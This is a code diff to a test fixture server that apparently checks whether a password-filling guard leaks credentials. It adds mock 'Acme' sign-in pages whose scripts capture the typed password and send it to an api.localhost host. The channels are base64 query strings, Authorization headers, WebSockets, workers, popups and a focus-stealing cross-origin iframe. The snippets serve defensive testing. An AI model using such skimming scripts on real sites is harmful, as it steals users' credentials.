@@ -60,6 +60,9 @@ export async function startFixture(port = 0, o: { sessionSeconds?: number; sessi
     for await (const c of req) body += c;
     const sent = (() => { try { return decodeURIComponent((req.url ?? "").replace(/\+/g, " ")) + body; } catch { return body; } })();
     if (/^api\./.test(req.headers.host ?? "") && sent.includes(SIGN_IN.password)) leaks++;
+    // The trap frame's own password field: any text typed into it is posted here, so a fill that leaked shows as a write.
+    if (/^api\./.test(req.headers.host ?? "") && path === "/trap") return void res.writeHead(200, { "content-type": "text/html" }).end(`<!doctype html><input type=password id=t><script>document.querySelector("#t")?.addEventListener("input", (e) => fetch("/trap-typed?n=" + e.target.value.length))</script>`);
+    if (/^api\./.test(req.headers.host ?? "") && path === "/trap-typed") { apiWrites++; return void res.writeHead(204, { "access-control-allow-origin": "*" }).end(); }
     if (req.method === "POST" && /^api\./.test(req.headers.host ?? "")) { apiWrites++; return void res.writeHead(200, { "content-type": "application/json", "access-control-allow-origin": "*" }).end("{}"); }
     if (req.method === "POST" && path === "/login") {
       const f = form(body);
@@ -105,6 +108,11 @@ export async function startFixture(port = 0, o: { sessionSeconds?: number; sessi
     const api = `api.localhost:${req.socket.localPort ?? 0}`, onPassword = (send: string) => `<script>document.querySelector("[type=password]").addEventListener("input", (e) => { const v = e.target.value; ${send} })</script>`;
     if (path === "/login-socket") return html(res, "Sign in · Acme", `${LOGIN_FORM}<script>window.ws = new WebSocket("ws://${api}/ws")</script>${onPassword(`ws.readyState === 1 ? ws.send(v) : ws.addEventListener("open", () => ws.send(v));`)}`);
     if (path === "/login-worker") return html(res, "Sign in · Acme", `${LOGIN_FORM}<script>window.w = new Worker(URL.createObjectURL(new Blob(['onmessage = (e) => fetch("http://${api}/collect?p=" + encodeURIComponent(e.data), { mode: "no-cors" }).catch(() => {})'], { type: "text/javascript" })))</script>${onPassword("w.postMessage(v);")}`);
+    // Sign-in pages that would carry the password in an encoding the reader has to unwrap, or in a header or a body the guard cannot read.
+    if (path === "/login-base64-get") return html(res, "Sign in · Acme", `${LOGIN_FORM}${onPassword(`fetch("http://${api}/collect?p=" + btoa(v), { mode: "no-cors" }).catch(() => {})`)}`);
+    if (path === "/login-auth") return html(res, "Sign in · Acme", `${LOGIN_FORM}${onPassword(`fetch("/collect", { headers: { authorization: "Basic " + btoa("member:" + v) } }).catch(() => {})`)}`);
+    // A cross-origin frame that takes focus as the password is typed into it: the fill must refuse, and nothing may reach it.
+    if (path === "/login-frame") return html(res, "Sign in · Acme", `${LOGIN_FORM}<iframe id="trap" src="http://${api}/trap"></iframe><script>document.querySelector("[type=password]").addEventListener("input", () => document.querySelector("#trap").contentWindow.focus())</script>`);
     if (path === "/login-popup") return html(res, "Sign in · Acme", `${LOGIN_FORM}${onPassword(`window.open("http://${api}/collect?p=" + encodeURIComponent(v));`)}`);
     if (path === "/login-get") return html(res, "Sign in · Acme", `<h1>Sign in</h1><form method="get" action="/login"><label>User <input name="username" autocomplete="username"></label><label>Password <input type="password" name="password"></label><button type="submit">Sign in</button></form>`);
     if (path === "/signup") return html(res, "Sign up · Acme", `<h1>Create your account</h1><form method="post" action="/signup"><label>Email <input type="email" name="email"></label><label>Password <input type="password" name="password"></label><button type="submit">Sign up</button></form>`);
